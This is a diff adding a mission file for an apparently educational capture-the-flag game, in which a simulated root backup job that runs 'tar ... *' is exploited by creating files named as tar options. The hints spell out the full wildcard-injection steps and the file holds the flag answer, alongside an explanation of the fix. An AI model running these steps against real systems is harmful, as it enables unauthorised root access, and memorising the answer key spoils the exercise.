@@ -1,0 +1,128 @@
+{
+  "schemaVersion": 1,
+  "id": "wild-card",
+  "order": 42,
+  "chapter": 12,
+  "difficulty": "hard",
+  "points": 7800,
+  "title": "Wild Card",
+  "summary": "Root packs everything in the folder. What if a file's name isn't just a name?",
+  "briefing": "The shared folder `/srv/uploads` on dottech-files is backed up every five minutes, by a scheduled job that runs as root.\n\nSam has learned from every report you've written. The script can only be changed by root. Its commands have full paths. The backup ends up where only root can read it. What's left to attack?\n\nOnly the files themselves: anyone may put files in the folder. The script packs them with `*`. The shell replaces the star with **the names of all the files** before the command starts. The command never sees a star, only a list of words. And it can't tell which words were meant as names.\n\nYou have **written permission** for this last test of the chapter. Read `/root/flag.txt`.",
+  "objective": "Use file names to make root's backup job run a command of yours, and read /root/flag.txt.",
+  "debrief": "The script said `tar … *`. After the shell had filled in the star, two of the \"files\" were `--checkpoint=1` and `--checkpoint-action=exec=sh run.sh`. To `tar` those aren't files. They're options, and one of them says: run this. As root.\n\nThis is **wildcard injection**. `tar` is the best-known case, but `chown`, `chmod` and `rsync` have options that can be abused the same way. You changed nothing you weren't allowed to change: you only created files in a folder made for it.\n\nThe fix is two characters. With `./*` every name begins with `./` and can't be an option. `--` before the star works too: it means \"no more options after this\". Better still, pack the folder itself (`tar -czf backup.tgz -C /srv uploads`) and let the job run as a user who can't do much.\n\nIt's the same lesson as in SQL injection and cross-site scripting: **data that is read as instructions**. This time the data was a file name.\n\nChapter 12 done. You came in as an ordinary user three times, and left as root every time.",
+  "flag": "FLAG{4_n4m3_1s_4n_0pt10n}",
+  "hints": [
+    "Read `/etc/crontab` and the script it runs. A file can be called almost anything, also something that begins with `--`. `help tar` tells you what tar can do at a *checkpoint*. In which folder would such a file have to be?",
+    "tar needs two options: `--checkpoint=1` and `--checkpoint-action=exec=sh run.sh`. Create files with exactly those names in `/srv/uploads`: `touch -- '--checkpoint=1'`, where `--` lets a name begin with a dash. Put what root should do in `run.sh`, and let it save the answer where you can read it.",
+    "Run `cd /srv/uploads`, `echo 'cat /root/flag.txt > /tmp/flag.txt' > run.sh`, `touch -- '--checkpoint=1'` and `touch -- '--checkpoint-action=exec=sh run.sh'`. Then wait with `sleep 5m` and run `cat /tmp/flag.txt`."
+  ],
+  "skills": [ "wildcards", "tar", "scheduled-tasks", "touch", "redirection" ],
+  "techniques": [ "wildcard-injection" ],
+  "mails": [
+    {
+      "trigger": "assigned",
+      "from": "Vera Lind",
+      "role": "Head of Security",
+      "subject": "Sam's best script",
+      "body": "Hi {player},\n\nSam has written a new backup job for dottech-files and asked me to check it. I read it twice, and I think it's good: full paths, only root can change it, and nobody else can read the backup.\n\nI \"think\" isn't good enough for a job that runs as root every five minutes. Try to break it. If you can't, Sam gets to frame it.\n\nMission: **Wild Card**.\n\nVera"
+    },
+    {
+      "trigger": "solved",
+      "from": "Sam Nilsson",
+      "role": "System administrator",
+      "subject": "Re: Sam's best script",
+      "body": "Hi {player},\n\nI looked at the folder for a good ten minutes. A file. Called `--checkpoint-action=exec=sh run.sh`. I thought my screen was broken.\n\nIt says `./*` now, and the job runs as a user who can read the uploads and nothing more. I've put the old version of the script in a frame anyway, with your two files under it. It hangs next to the server room door, as a warning.\n\nThanks for not letting me find this out from somebody else.\n\nSam"
+    }
+  ],
+  "fileSystem": {
+    "hostname": "dottech-files",
+    "directories": [
+      { "path": "/srv/uploads", "owner": "root", "mode": "777" },
+      { "path": "/opt/scripts", "owner": "root", "mode": "755" },
+      { "path": "/var/backups", "owner": "root", "mode": "700" }
+    ],
+    "files": [
+      {
+        "path": "/etc/crontab",
+        "owner": "root",
+        "mode": "644",
+        "lines": [
+          "# /etc/crontab: system-wide crontab",
+          "# Each line: minute hour day month weekday  user  command",
+          "",
+          "*/5 *  *  *  *    root  /opt/scripts/backup-uploads.sh"
+        ]
+      },
+      {
+        "path": "/opt/scripts/backup-uploads.sh",
+        "owner": "root",
+        "mode": "755",
+        "lines": [
+          "#!/bin/bash",
+          "# Backs up the shared folder. Only root can change this script,",
+          "# and only root can read the backup. – Sam",
+          "",
+          "cd /srv/uploads",
+          "/usr/bin/tar -czf /var/backups/uploads.tgz *"
+        ]
+      },
+      { "path": "/bin/bash", "owner": "root", "mode": "755", "content": "\u007fELF\u0002\u0001\u0001\u0000\u0000GNU bash, version 5.2\u0000" },
+      {
+        "path": "/srv/uploads/README.txt",
+        "owner": "root",
+        "mode": "644",
+        "lines": [
+          "Shared folder. Everyone may put files here.",
+          "Everything is backed up every five minutes."
+        ]
+      },
+      {
+        "path": "/srv/uploads/lunch-menu.txt",
+        "lines": [
+          "Monday     soup",
+          "Tuesday    soup again",
+          "Wednesday  Sam pays"
+        ]
+      },
+      {
+        "path": "/srv/uploads/meeting-notes.txt",
+        "lines": [
+          "Decided: the new office plant is called Root.",
+          "Not decided: who waters it."
+        ]
+      },
+      {
+        "path": "/var/log/cron.log",
+        "owner": "root",
+        "mode": "644",
+        "lines": [
+          "Mar 14 08:50:01 dottech-files CRON[2530]: (root) CMD (/opt/scripts/backup-uploads.sh)",
+          "Mar 14 08:55:01 dottech-files CRON[2535]: (root) CMD (/opt/scripts/backup-uploads.sh)",
+          "Mar 14 09:00:01 dottech-files CRON[2540]: (root) CMD (/opt/scripts/backup-uploads.sh)"
+        ]
+      },
+      {
+        "path": "/home/user/scope.txt",
+        "lines": [
+          "PENETRATION TEST – BACKUP OF THE SHARED FOLDER",
+          "",
+          "Target:  dottech-files",
+          "Goal:    can an ordinary user become root through the backup job?",
+          "Proof:   the contents of /root/flag.txt",
+          "",
+          "Approved by: Vera Lind (Head of Security), Sam Nilsson (admin)"
+        ]
+      },
+      {
+        "path": "/root/flag.txt",
+        "owner": "root",
+        "mode": "600",
+        "lines": [
+          "Root ran a command that was hidden in a file name.",
+          "",
+          "FLAG{4_n4m3_1s_4n_0pt10n}"
+        ]
+      }
+    ]
+  }
+}
